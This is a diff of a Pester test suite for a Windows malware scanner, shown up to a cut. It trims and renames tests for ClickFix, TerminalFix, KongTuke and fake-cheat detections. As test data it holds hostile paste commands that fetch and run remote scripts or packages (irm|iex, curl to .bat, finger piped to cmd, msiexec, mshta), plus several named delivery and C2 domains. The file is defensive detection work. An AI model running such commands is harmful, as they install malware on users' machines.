@@ -452,16 +452,6 @@ Describe 'ClickFix clipboard and PowerShell history' {
         ($verdict.Reasons -join '; ') | Should -Match 'browser-cache'
     }
 
-    It 'recognises the 2026 ClickFix AI agent domain and runner as lures' {
-        $verdict = Get-ClickFixVerdict -Text 'powershell -c "Invoke-WebRequest https://wln.ink/api"'
-        $verdict.Match | Should -BeTrue
-        ($verdict.Reasons -join '; ') | Should -Match 'AI agent domain'
-
-        $runner = Get-ClickFixVerdict -Text 'powershell -File $env:LOCALAPPDATA\PDFViewer\run-ai.ps1'
-        $runner.Match | Should -BeTrue
-        ($runner.Reasons -join '; ') | Should -Match 'task runner'
-    }
-
     It 'recognises remote msiexec, mshta and encoded PowerShell lures' {
         (Get-ClickFixVerdict -Text 'msiexec /i https://example.invalid/setup.msi /qn').Match | Should -BeTrue
         (Get-ClickFixVerdict -Text 'mshta https://example.invalid/verify').Match | Should -BeTrue
@@ -543,11 +533,11 @@ Describe 'ClickFix clipboard and PowerShell history' {
         ($msi.Reasons -join '; ') | Should -Match 'msiexec loads a remote package'
     }
 
-    It 'recognises the TerminalFix headless conhost and Cloudflare terminal lure' {
+    It 'recognises a headless console and a fake Cloudflare terminal check' {
         $payload = @(
             'cls;'
             "Write-Host 'Starting Cloudflare verification...';"
-            "saps conhost -Args '--headless','powershell','-c','iwr -Uri https://cloudredirect.online/get_verify?i=78XX -OutF x.zip';"
+            "saps conhost -Args '--headless','powershell','-c','iwr -Uri https://example.invalid/x -OutF x.zip';"
             "Write-Host 'I am not a robot - Cloudflare ID: d0a0418f20770f67'"
         ) -join "`n"
         $verdict = Get-ClickFixVerdict -Text $payload
@@ -561,15 +551,10 @@ Describe 'ClickFix clipboard and PowerShell history' {
         $chainVerdict.Match | Should -BeTrue
         ($chainVerdict.Reasons -join '; ') | Should -Match 'hides a folder and adds a Run key'
 
-        $c2 = Get-ClickFixVerdict -Text 'pythonw.exe client.py --server forest-pet.com --port 443'
-        $c2.Match | Should -BeTrue
-        ($c2.Reasons -join '; ') | Should -Match 'TerminalFix delivery domain'
-        (Get-ClickFixVerdict -Text 'https://qurl.sh/abc').Match | Should -BeFalse
-
         (Get-ClickFixVerdict -Text 'irm https://example.invalid/install.ps1 | iex').Match | Should -BeFalse
     }
 
-    It 'reports a multi-line TerminalFix paste in PowerShell history as a trace' {
+    It 'reports a multi-line paste in PowerShell history as a trace' {
         $history = Join-Path $TestDrive ('history-' + [guid]::NewGuid().ToString('N') + '.txt')
         Set-Content -LiteralPath $history -Value @(
             'Get-Date',
@@ -613,449 +598,13 @@ Describe 'ClickFix clipboard and PowerShell history' {
     }
 }
 
-Describe 'TerminalFix guard' {
+Describe 'Pasted commands' {
 
     BeforeAll {
-        function Invoke-TerminalFixGuard {
-            param([hashtable]$Splat = @{})
-
-            $parameters = @{
-                ProgramDataDir = ''
-                UserProfile    = ''
-                PublicDir      = ''
-                Tasks          = @()
-                Processes      = @()
-                RunValues      = @()
-            }
-            foreach ($key in $Splat.Keys) { $parameters[$key] = $Splat[$key] }
-            Test-TerminalFix @parameters
-        }
+        $script:PasteKey = 'HKCU:\Software\MBSR-Paste-' + [guid]::NewGuid().ToString('N')
     }
 
-    BeforeEach {
-        $script:Findings    = New-Object System.Collections.Generic.List[object]
-        $script:Targets     = @{}
-        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
-        $script:CheckOpen   = $false
-        $script:CheckName   = ''
-        $script:CheckCount  = 0
-        $script:SilentScan  = $true
-    }
-
-    It 'flags a hidden backup-vendor ProgramData folder with bin.exe as a confirmed High finding' {
-        $programData = Join-Path $TestDrive ('ProgramData-' + [guid]::NewGuid().ToString('N'))
-        $folder = Join-Path $programData 'ArcserveUDP'
-        New-Item -ItemType Directory -Path $folder -Force | Out-Null
-        Set-Content -LiteralPath (Join-Path $folder 'bin.exe') -Value 'MZ'
-        $item = Get-Item -LiteralPath $folder -Force
-        $item.Attributes = $item.Attributes -bor [IO.FileAttributes]::Hidden
-
-        Invoke-TerminalFixGuard -Splat @{ ProgramDataDir = $programData }
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'TERMINALFIX-STAGING'
-        $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Tier | Should -Be 'Fix'
-        $script:Findings[0].Action | Should -Be 'Quarantine'
-        $script:Findings[0].Target | Should -Be $folder
-        $script:Findings[0].Evidence | Should -Match 'hidden folder'
-        $script:Findings[0].Evidence | Should -Match 'bin\.exe'
-        Test-Path -LiteralPath (Join-Path $folder 'bin.exe') | Should -BeTrue
-    }
-
-    It 'flags a hidden three-digit profile folder with bin.exe but not an ordinary folder' {
-        $profile = Join-Path $TestDrive ('profile-' + [guid]::NewGuid().ToString('N'))
-        $hidden = Join-Path $profile '251'
-        $normal = Join-Path $profile '252'
-        New-Item -ItemType Directory -Path $hidden -Force | Out-Null
-        New-Item -ItemType Directory -Path $normal -Force | Out-Null
-        Set-Content -LiteralPath (Join-Path $hidden 'bin.exe') -Value 'MZ'
-        Set-Content -LiteralPath (Join-Path $normal 'bin.exe') -Value 'MZ'
-        $item = Get-Item -LiteralPath $hidden -Force
-        $item.Attributes = $item.Attributes -bor [IO.FileAttributes]::Hidden
-
-        Invoke-TerminalFixGuard -Splat @{ UserProfile = $profile }
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'TERMINALFIX-STAGING'
-        $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Tier | Should -Be 'Fix'
-        $script:Findings[0].Action | Should -Be 'Quarantine'
-        $script:Findings[0].Target | Should -Be $hidden
-        $script:Findings[0].Evidence | Should -Match 'hidden folder containing bin\.exe'
-    }
-
-    It 'flags the Public Python client staging folder as a confirmed High finding' {
-        $public = Join-Path $TestDrive ('Users\Public-' + [guid]::NewGuid().ToString('N'))
-        $pythonDir = Join-Path $public 'python'
-        New-Item -ItemType Directory -Path $pythonDir -Force | Out-Null
-        Set-Content -LiteralPath (Join-Path $pythonDir 'client.py') -Value 'print(1)'
-        Set-Content -LiteralPath (Join-Path $pythonDir 'pythonw.exe') -Value 'MZ'
-
-        Invoke-TerminalFixGuard -Splat @{ PublicDir = $public }
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'TERMINALFIX-PYTHON'
-        $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Tier | Should -Be 'Fix'
-        $script:Findings[0].Action | Should -Be 'Quarantine'
-        $script:Findings[0].Target | Should -Be (Join-Path $pythonDir 'client.py')
-        $script:Findings[0].Evidence | Should -Match 'client\.py'
-    }
-
-    It 'flags autorun values pointing at TerminalFix staging paths' {
-        $values = @(
-            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'snowflake'; Value = 'C:\Users\Test\251\bin.exe' },
-            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'OneDrive'; Value = 'C:\Program Files\Microsoft OneDrive\OneDrive.exe /background' }
-        )
-
-        Invoke-TerminalFixGuard -Splat @{ RunValues = $values }
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'TERMINALFIX-RUN'
-        $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Tier | Should -Be 'Fix'
-        $script:Findings[0].Action | Should -Be 'RemoveValue'
-        $script:Findings[0].Target | Should -Match 'snowflake'
-        $script:Findings[0].Evidence | Should -Match 'three-digit profile folder'
-    }
-
-    It 'flags scheduled tasks that run from a backup-vendor ProgramData folder' {
-        $task = [pscustomobject]@{
-            TaskName = 'ArcserveUDP'; TaskPath = '\'
-            Actions  = @([pscustomobject]@{ Execute = 'C:\ProgramData\ArcserveUDP\bin.exe'; Arguments = '' })
-        }
-        $normal = [pscustomobject]@{
-            TaskName = 'NormalTask'; TaskPath = '\Vendor\'
-            Actions  = @([pscustomobject]@{ Execute = 'C:\Program Files\Vendor\app.exe'; Arguments = '--background' })
-        }
-
-        Invoke-TerminalFixGuard -Splat @{ Tasks = @($task, $normal) }
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'TERMINALFIX-TASK'
-        $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Tier | Should -Be 'Fix'
-        $script:Findings[0].Action | Should -Be 'UnregisterTask'
-        $script:Findings[0].Target | Should -Be '\ArcserveUDP'
-        $script:Findings[0].Evidence | Should -Match 'backup-vendor ProgramData folder'
-    }
-
-    It 'flags processes running from staging paths or a ClickFix command line' {
-        $processes = @(
-            [pscustomobject]@{
-                Name = 'pythonw.exe'; ProcessId = 910
-                ExecutablePath = 'C:\Users\Public\python\pythonw.exe'
-                CommandLine = 'pythonw.exe client.py --server forest-pet.com --port 443 --uuid 1234'
-            },
-            [pscustomobject]@{
-                Name = 'powershell.exe'; ProcessId = 911
-                ExecutablePath = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
-                CommandLine = 'powershell.exe -w hidden -c "irm https://example.invalid/a.ps1 | iex"'
-            },
-            [pscustomobject]@{
-                Name = 'notepad.exe'; ProcessId = 912
-                ExecutablePath = 'C:\Windows\System32\notepad.exe'
-                CommandLine = 'notepad.exe notes.txt'
-            }
-        )
-
-        Invoke-TerminalFixGuard -Splat @{ Processes = $processes }
-
-        $script:Findings.Count | Should -Be 2
-        @($script:Findings | Where-Object { $_.Rule -eq 'TERMINALFIX-PROCESS' }).Count | Should -Be 2
-        @($script:Findings | Where-Object { $_.Severity -eq 'High' -and $_.Tier -eq 'Fix' }).Count | Should -Be 2
-        $script:Findings[0].Target | Should -Be 'pythonw.exe (PID 910)'
-        $script:Findings[0].Evidence | Should -Match 'Public Python staging folder'
-        $script:Findings[1].Target | Should -Be 'powershell.exe (PID 911)'
-        $script:Findings[1].Evidence | Should -Match 'ClickFix-style command line'
-    }
-
-    It 'leaves ordinary folders, Run values, tasks and processes alone' {
-        $programData = Join-Path $TestDrive ('ProgramData-' + [guid]::NewGuid().ToString('N'))
-        $folder = Join-Path $programData 'CommvaultCompleteBackup'
-        New-Item -ItemType Directory -Path $folder -Force | Out-Null
-        $profile = Join-Path $TestDrive ('profile-' + [guid]::NewGuid().ToString('N'))
-        $empty = Join-Path $profile '123'
-        New-Item -ItemType Directory -Path $empty -Force | Out-Null
-        $item = Get-Item -LiteralPath $empty -Force
-        $item.Attributes = $item.Attributes -bor [IO.FileAttributes]::Hidden
-        $public = Join-Path $TestDrive ('Users\Public-' + [guid]::NewGuid().ToString('N'))
-        New-Item -ItemType Directory -Path (Join-Path $public 'python') -Force | Out-Null
-        Set-Content -LiteralPath (Join-Path $public 'python\notes.txt') -Value 'hello'
-
-        $values = @(
-            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'OneDrive'; Value = 'C:\Program Files\Microsoft OneDrive\OneDrive.exe /background' }
-        )
-        $task = [pscustomobject]@{
-            TaskName = 'NormalTask'; TaskPath = '\Vendor\'
-            Actions  = @([pscustomobject]@{ Execute = 'C:\Program Files\Vendor\app.exe'; Arguments = '--background' })
-        }
-        $process = [pscustomobject]@{
-            Name = 'notepad.exe'; ProcessId = 700; CommandLine = 'notepad.exe notes.txt'; ExecutablePath = 'C:\Windows\System32\notepad.exe'
-        }
-
-        Invoke-TerminalFixGuard -Splat @{
-            ProgramDataDir = $programData
-            UserProfile = $profile
-            PublicDir = $public
-            RunValues = $values
-            Tasks = @($task)
-            Processes = @($process)
-        }
-
-        $script:Findings.Count | Should -Be 0
-    }
-}
-
-Describe 'KongTuke worm and CrashFix guard' {
-
-    BeforeAll {
-        # Built from parts so this file never contains the marker lines.
-        $script:WormMarker = 'vclimg' + '370'
-
-        function New-GuardFolder {
-            param([string]$Name)
-            $path = Join-Path $TestDrive ($Name + '-' + [guid]::NewGuid().ToString('N'))
-            New-Item -ItemType Directory -Path $path -Force | Out-Null
-            return $path
-        }
-
-        function Invoke-KongTukeGuard {
-            param([hashtable]$Splat = @{})
-            $empty = New-GuardFolder 'empty'
-            $arguments = @{
-                AppData = $empty; LocalAppData = $empty; TempDir = $empty; PublicDir = $empty
-                ScriptRoots = @(); RunValues = @(); Tasks = @(); Processes = @()
-            }
-            foreach ($key in $Splat.Keys) { $arguments[$key] = $Splat[$key] }
-            Test-KongTuke @arguments
-        }
-    }
-
-    BeforeEach {
-        $script:Findings = New-Object System.Collections.Generic.List[object]
-        $script:Targets  = @{}
-    }
-
-    It 'flags SUOMIRAT files in the Windows Themes folder' {
-        $appData = New-GuardFolder 'roaming'
-        $themes = Join-Path $appData 'Microsoft\Windows\Themes'
-        New-Item -ItemType Directory -Path $themes -Force | Out-Null
-        Set-Content -LiteralPath (Join-Path $themes 'vclreg.exe') -Value 'x'
-        Set-Content -LiteralPath (Join-Path $themes 'vclx370.dat') -Value 'x'
-        Set-Content -LiteralPath (Join-Path $themes 'TranscodedWallpaper') -Value 'x'
-
-        Invoke-KongTukeGuard @{ AppData = $appData }
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'KONGTUKE-STAGING'
-        $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Tier | Should -Be 'Fix'
-        $script:Findings[0].Action | Should -Be 'Quarantine'
-        $script:Findings[0].Evidence | Should -Be 'files: vclreg.exe, vclx370.dat'
-    }
-
-    It 'asks for a review of an unknown program in the Themes folder' {
-        $appData = New-GuardFolder 'roaming'
-        $themes = Join-Path $appData 'Microsoft\Windows\Themes'
-        New-Item -ItemType Directory -Path $themes -Force | Out-Null
-        Set-Content -LiteralPath (Join-Path $themes 'z.bat') -Value 'echo hi'
-
-        Invoke-KongTukeGuard @{ AppData = $appData }
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'KONGTUKE-THEMES-REVIEW'
-        $script:Findings[0].Severity | Should -Be 'Medium'
-    }
-
-    It 'leaves normal theme files and the real thumbnail cache alone' {
-        $appData = New-GuardFolder 'roaming'
-        $themes = Join-Path $appData 'Microsoft\Windows\Themes'
-        New-Item -ItemType Directory -Path (Join-Path $themes 'CachedFiles') -Force | Out-Null
-        foreach ($name in 'TranscodedWallpaper', 'slideshow.ini', 'Custom.theme') {
-            Set-Content -LiteralPath (Join-Path $themes $name) -Value 'x'
-        }
-        $local = New-GuardFolder 'local'
-        $explorer = Join-Path $local 'Microsoft\Windows\Explorer'
-        New-Item -ItemType Directory -Path $explorer -Force | Out-Null
-        Set-Content -LiteralPath (Join-Path $explorer 'thumbcache_idx.db') -Value 'x'
-
-        Invoke-KongTukeGuard @{ AppData = $appData; LocalAppData = $local }
-
-        $script:Findings.Count | Should -Be 0
-    }
-
-    It 'flags the hidden browser profile that stores captured activity' {
-        $local = New-GuardFolder 'local'
-        $hidden = Join-Path $local 'Microsoft\Windows\Explorer\b0'
-        New-Item -ItemType Directory -Path $hidden -Force | Out-Null
-        Set-Content -LiteralPath (Join-Path $hidden 'thumbcache_idx.db') -Value 'x'
-
-        Invoke-KongTukeGuard @{ LocalAppData = $local }
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'KONGTUKE-PROFILE'
-        $script:Findings[0].Severity | Should -Be 'High'
-    }
-
-    It 'flags scripts the worm changed and leaves the files untouched' {
-        $root = New-GuardFolder 'documents'
-        $nested = Join-Path $root 'work\scripts'
-        New-Item -ItemType Directory -Path $nested -Force | Out-Null
-        $infected = Join-Path $nested 'backup.ps1'
-        Set-Content -LiteralPath $infected -Value @(
-            ('# ' + $script:WormMarker), 'Start-Process notepad', ('# ' + $script:WormMarker + '-end'), 'Copy-Item a b'
-        )
-        $startup = Join-Path $root 'ThemeCache.cmd'
-        Set-Content -LiteralPath $startup -Value @(
-            ('rem ' + $script:WormMarker), 'start "" /min "x"', ('rem ' + $script:WormMarker + '-end')
-        )
-        $before = (Get-FileHash -LiteralPath $infected).Hash
-
-        Invoke-KongTukeGuard @{ ScriptRoots = @($root) }
-
-        $script:Findings.Count | Should -Be 2
-        ($script:Findings | Where-Object { $_.Rule -eq 'KONGTUKE-INJECTED' }).Target | Should -Be $infected
-        ($script:Findings | Where-Object { $_.Rule -eq 'KONGTUKE-STARTUP' }).Target | Should -Be $startup
-        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 2
-        (Get-FileHash -LiteralPath $infected).Hash | Should -Be $before
-    }
-
-    It 'does not flag scripts that only mention the marker or a Delphi package' {
-        $root = New-GuardFolder 'documents'
-        Set-Content -LiteralPath (Join-Path $root 'build.cmd') -Value ('copy bin\' + $script:WormMarker + '.bpl dist')
-        Set-Content -LiteralPath (Join-Path $root 'notes.ps1') -Value ('# search for ' + $script:WormMarker + ' and ' + $script:WormMarker + '-end')
-
-        Invoke-KongTukeGuard @{ ScriptRoots = @($root) }
-
-        $script:Findings.Count | Should -Be 0
-        Get-KongTukePathHit -Text 'C:\Program Files (x86)\Embarcadero\Studio\37.0\bin\vclx370.bpl' | Should -Be ''
-        Get-KongTukePathHit -Text 'C:\Projects\App\dist\vclimg370.bpl' | Should -Be ''
-    }
-
-    It 'flags ModeloRAT Python and only reviews a plain WinPython folder' {
-        $appData = New-GuardFolder 'roaming'
-        $bad = Join-Path $appData 'WPy64-31401'
-        $plain = Join-Path $appData 'WPy64-31300'
-        New-Item -ItemType Directory -Path $bad, $plain -Force | Out-Null
-        Set-Content -LiteralPath (Join-Path $bad 'modes.py') -Value 'x'
-
-        Invoke-KongTukeGuard @{ AppData = $appData }
-
-        $script:Findings.Count | Should -Be 2
-        ($script:Findings | Where-Object { $_.Target -eq $bad }).Severity | Should -Be 'High'
-        ($script:Findings | Where-Object { $_.Target -eq $plain }).Severity | Should -Be 'Medium'
-    }
-
-    It 'flags finger.exe renamed to ct.exe but not another ct.exe' {
-        $finger = Join-Path $env:SystemRoot 'System32\finger.exe'
-        if (-not (Test-Path -LiteralPath $finger)) { Set-ItResult -Skipped -Because 'finger.exe is not installed'; return }
-        $temp = New-GuardFolder 'temp'
-        Copy-Item -LiteralPath $finger -Destination (Join-Path $temp 'ct.exe')
-        $other = New-GuardFolder 'temp'
-        Set-Content -LiteralPath (Join-Path $other 'ct.exe') -Value 'x'
-
-        Invoke-KongTukeGuard @{ TempDir = $temp }
-        Invoke-KongTukeGuard @{ TempDir = $other }
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'KONGTUKE-FINGER'
-        $script:Findings[0].Target | Should -Be (Join-Path $temp 'ct.exe')
-    }
-
-    It 'flags the NexShield extension ID' {
-        $local = New-GuardFolder 'local'
-        $path = Join-Path $local ('Google\Chrome\User Data\Default\Extensions\' + $script:KongTukeExtensionId)
-        New-Item -ItemType Directory -Path $path -Force | Out-Null
-
-        Invoke-KongTukeGuard @{ LocalAppData = $local }
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'KONGTUKE-EXTENSION'
-        $script:Findings[0].Target | Should -Be $path
-    }
-
-    It 'flags Run values, tasks and processes with a removal action' {
-        $key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'
-        $values = @(
-            [pscustomobject]@{ Key = $key; Name = 'ThemeCache'; Value = 'C:\Users\Test\x.cmd' },
-            [pscustomobject]@{ Key = $key; Name = 'Spotify47'; Value = '"C:\Users\Test\AppData\Roaming\WPy64-31401\python\pythonw.exe" "C:\Users\Test\AppData\Roaming\WPy64-31401\python\modes.py"' },
-            [pscustomobject]@{ Key = $key; Name = 'MonitoringService'; Value = 'C:\Program Files\Vendor\monitor.exe' }
-        )
-        $tasks = @(
-            [pscustomobject]@{ TaskName = 'SoftwareProtection'; TaskPath = '\'; Actions = @([pscustomobject]@{ Execute = 'C:\Users\Test\AppData\Roaming\p\run.exe'; Arguments = 'udp.pyw' }) },
-            [pscustomobject]@{ TaskName = 'SoftwareProtection'; TaskPath = '\Vendor\'; Actions = @([pscustomobject]@{ Execute = 'C:\Program Files\Vendor\a.exe'; Arguments = '' }) },
-            [pscustomobject]@{ TaskName = 'SvcRestartTask'; TaskPath = '\Microsoft\Windows\SoftwareProtectionPlatform\'; Actions = @([pscustomobject]@{ Execute = '%SystemRoot%\System32\sc.exe'; Arguments = 'start sppsvc' }) }
-        )
-        $processes = @(
-            [pscustomobject]@{ Name = 'vclreg.exe'; ProcessId = 901; ExecutablePath = 'C:\Users\Test\AppData\Roaming\Microsoft\Windows\Themes\vclreg.exe'; CommandLine = 'vclreg.exe -q vclx370.dat' },
-            [pscustomobject]@{ Name = 'bds.exe'; ProcessId = 902; ExecutablePath = 'C:\Program Files (x86)\Embarcadero\Studio\37.0\bin\bds.exe'; CommandLine = 'bds.exe' }
-        )
-
-        Invoke-KongTukeGuard @{ RunValues = $values; Tasks = $tasks; Processes = $processes }
-
-        @($script:Findings | Where-Object { $_.Rule -eq 'KONGTUKE-RUN' }).Count | Should -Be 2
-        @($script:Findings | Where-Object { $_.Rule -eq 'KONGTUKE-PROCESS' }).Count | Should -Be 1
-        ($script:Findings | Where-Object { $_.Target -eq '\SoftwareProtection' }).Severity | Should -Be 'High'
-        ($script:Findings | Where-Object { $_.Target -eq '\Vendor\SoftwareProtection' }).Severity | Should -Be 'Medium'
-        $script:Findings.Count | Should -Be 5
-        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 5
-    }
-
-    It 'recognises the KongTuke and CrashFix paste commands' {
-        (Get-ClickFixVerdict -Text 'cmd /c start /wait /min cmd /c "cd %APPDATA%\Microsoft\Windows\Themes&(echo.url https://example.invalid/ue/c/a)|%WINDIR%\System32\curl.exe -K- -m90 -oz.bat&z.bat"').Match | Should -BeTrue
-        (Get-ClickFixVerdict -Text 'cmd /c start "" /min cmd /c "copy %windir%\system32\finger.exe %temp%\ct.exe&%temp%\ct.exe user@192.0.2.1|cmd"').Match | Should -BeTrue
-    }
-
-    It 'does not call a documented curl installer a lure' {
-        (Get-ClickFixVerdict -Text 'curl -fsSL https://example.invalid/install.cmd -o install.cmd && install.cmd && del install.cmd').Match | Should -BeFalse
-        (Get-ClickFixVerdict -Text 'curl.exe -L -o setup.zip https://example.invalid/setup.zip').Match | Should -BeFalse
-        (Get-ClickFixVerdict -Text 'finger user@example.invalid').Match | Should -BeFalse
-    }
-
-    It 'reports KongTuke domains in the DNS cache as a low trace only' {
-        Test-Network -Connections @() -DnsText 'Record Name . . . : syncservice9638.com'
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'KONGTUKE-DNS'
-        $script:Findings[0].Severity | Should -Be 'Low'
-        foreach ($domain in $script:KongTukeDomains) { $script:KnownC2Domains | Should -Not -Contain $domain }
-        $script:KnownC2Domains.Count | Should -Be 27
-    }
-}
-
-Describe 'Fake cheat and GTA 6 guard' {
-
-    BeforeAll {
-        $script:FakeKey = 'HKCU:\Software\MBSR-Fake-' + [guid]::NewGuid().ToString('N')
-
-        function New-CheatFolder {
-            param([string]$Child = '')
-            $path = Join-Path $TestDrive ('f-' + [guid]::NewGuid().ToString('N'))
-            if ($Child) { $path = Join-Path $path $Child }
-            New-Item -ItemType Directory -Path $path -Force | Out-Null
-            return $path
-        }
-        function Invoke-FakeCheatGuard {
-            param([hashtable]$Splat = @{})
-            $empty = New-CheatFolder
-            $arguments = @{
-                UserProfile = $empty; LocalAppData = $empty; ProgramDataDir = $empty; TempDir = $empty; DownloadDirs = @()
-                SoftwareKey = $script:FakeKey; Tasks = @(); Processes = @(); RunValues = @()
-            }
-            foreach ($key in $Splat.Keys) { $arguments[$key] = $Splat[$key] }
-            Test-FakeCheat @arguments
-        }
-        function New-FakeTask {
-            param([string]$Path, [string]$Name, [string]$Execute, [string]$Arguments = '')
-            [pscustomobject]@{ TaskPath = $Path; TaskName = $Name; Actions = @([pscustomobject]@{ Execute = $Execute; Arguments = $Arguments }) }
-        }
-    }
-
-    AfterAll {
-        if (Test-Path -LiteralPath $script:FakeKey) { Remove-Item -LiteralPath $script:FakeKey -Recurse -Force }
-    }
+    AfterAll { if (Test-Path -LiteralPath $script:PasteKey) { Remove-Item -LiteralPath $script:PasteKey -Recurse -Force } }
 
     BeforeEach {
         $script:QuarantineRoot = Join-Path $TestDrive ('q-' + [guid]::NewGuid().ToString('N'))
@@ -1063,191 +612,6 @@ Describe 'Fake cheat and GTA 6 guard' {
         $script:Actions  = New-Object System.Collections.Generic.List[object]
         $script:Findings = New-Object System.Collections.Generic.List[object]
         $script:Targets  = @{}
-        if (Test-Path -LiteralPath $script:FakeKey) { Remove-Item -LiteralPath $script:FakeKey -Recurse -Force }
-    }
-
-    It 'has well-formed hashes and keeps new names out of the blocked list' {
-        $script:FakeCheatHashes.Count | Should -Be 126
-        foreach ($hash in $script:FakeCheatHashes.Keys) { $hash | Should -Match '^[0-9A-F]{64}$' }
-        foreach ($domain in $script:FakeCheatDomains) { $script:KnownC2Domains | Should -Not -Contain $domain }
-        foreach ($address in $script:FakeCheatAddresses) { $script:KnownC2 | Should -Not -Contain $address }
-        $script:KnownC2Domains.Count | Should -Be 27
-    }
-
-    It 'finds the fake RuntimeBroker.exe, quarantines it and restores it' {
-        $data = New-CheatFolder
-        $folder = Join-Path $data 'Windows\Microsoft'
-        New-Item -ItemType Directory -Path $folder -Force | Out-Null
-        $file = Join-Path $folder 'RuntimeBroker.exe'
-        Set-Content -LiteralPath $file -Value 'backdoor'
-        (Get-Item -LiteralPath $file).Attributes = 'Hidden, System'
-
-        Invoke-FakeCheatGuard @{ ProgramDataDir = $data }
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'FAKECHEAT-FILE'
-        $script:Findings[0].Tier | Should -Be 'Fix'
-
-        (Invoke-Finding $script:Findings[0]).Result | Should -Be 'quarantined'
-        Test-Path -LiteralPath $file | Should -BeFalse
-        Write-Manifest
-        Invoke-Restore -ManifestPath (Join-Path $script:QuarantineDir 'manifest.csv')
-        (Get-Content -LiteralPath $file -Force) | Should -Be 'backdoor'
-    }
-
-    It 'finds the loader folders by prefix and needs Application.exe inside' {
-        $local = New-CheatFolder
-        foreach ($name in @('pkgcache_8f2a', 'appdata_77', 'pkg_x1', 'localapp_9')) {
-            New-Item -ItemType Directory -Path (Join-Path $local $name) -Force | Out-Null
-            Set-Content -LiteralPath (Join-Path $local "$name\Application.exe") -Value 'x'
-        }
-        New-Item -ItemType Directory -Path (Join-Path $local 'pkg_empty') | Out-Null
-        New-Item -ItemType Directory -Path (Join-Path $local 'MyGame_1') | Out-Null
-        Set-Content -LiteralPath (Join-Path $local 'MyGame_1\Application.exe') -Value 'x'
-
-        Invoke-FakeCheatGuard @{ LocalAppData = $local }
-        $script:Findings.Count | Should -Be 4
-        @($script:Findings | Where-Object { $_.Tier -ne 'Fix' }).Count | Should -Be 0
-    }
-
-    It 'asks first when the program in such a folder is signed' {
-        Mock Test-IsSigned { $true }
-        $local = New-CheatFolder
-        New-Item -ItemType Directory -Path (Join-Path $local 'pkg_real') | Out-Null
-        Set-Content -LiteralPath (Join-Path $local 'pkg_real\Application.exe') -Value 'x'
-        Invoke-FakeCheatGuard @{ LocalAppData = $local }
-        $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Tier | Should -Be 'Review'
-    }
-
-    It 'flags a product folder with pkg.cache and leaves real tools in .local\bin alone' {
-        $user = New-CheatFolder
-        $bin = Join-Path $user '.local\bin'
-        foreach ($name in @('FakeCheat', 'uv', 'tool')) { New-Item -ItemType Directory -Path (Join-Path $bin $name) -Force | Out-Null }
-        Set-Content -LiteralPath (Join-Path $bin 'uv.exe') -Value 'x'
-        Set-Content -LiteralPath (Join-Path $bin 'uv\uv.exe') -Value 'x'
-        Set-Content -LiteralPath (Join-Path $bin 'tool\pkg.cache') -Value 'x'
-        Set-Content -LiteralPath (Join-Path $bin 'FakeCheat\FakeCheat.exe') -Value 'x'
-        Set-Content -LiteralPath (Join-Path $bin 'FakeCheat\pkg.cache') -Value 'x'
-
-        Invoke-FakeCheatGuard @{ UserProfile = $user }
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Target | Should -Be (Join-Path $bin 'FakeCheat')
-        $script:Findings[0].Tier | Should -Be 'Fix'
-    }
-
-    It 'asks about an unsigned program inside Contacts\lib' {
-        $user = New-CheatFolder
-        $folder = Join-Path $user 'Contacts\lib\Product'
-        New-Item -ItemType Directory -Path $folder -Force | Out-Null
-        Set-Content -LiteralPath (Join-Path $folder 'Product.exe') -Value 'x'
-        Invoke-FakeCheatGuard @{ UserProfile = $user }
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Tier | Should -Be 'Review'
-    }
-
-    It 'finds the AutoIt and REVSTEALER folders' {
-        $local = New-CheatFolder
-        foreach ($name in @('EcoPower Innovations', 'runtime-8.5.4611-win-x64', 'runtime-9.1.2-win-x64', 'runtime-20.1.0-win-x64')) {
-            New-Item -ItemType Directory -Path (Join-Path $local $name) | Out-Null
-        }
-        Set-Content -LiteralPath (Join-Path $local 'EcoPower Innovations\J.au3') -Value 'x'
-        foreach ($name in @('runtime-8.5.4611-win-x64', 'runtime-9.1.2-win-x64', 'runtime-20.1.0-win-x64')) {
-            Set-Content -LiteralPath (Join-Path $local "$name\node.exe") -Value 'x'
-        }
-        Set-Content -LiteralPath (Join-Path $local 'runtime-9.1.2-win-x64\w8hzp9rrug0345pvlqa224.js') -Value 'x'
-        Set-Content -LiteralPath (Join-Path $local 'runtime-20.1.0-win-x64\server.js') -Value 'x'
-
-        Invoke-FakeCheatGuard @{ LocalAppData = $local }
-        $script:Findings.Count | Should -Be 3
-        @($script:Findings | Where-Object { $_.Tier -eq 'Fix' }).Count | Should -Be 2
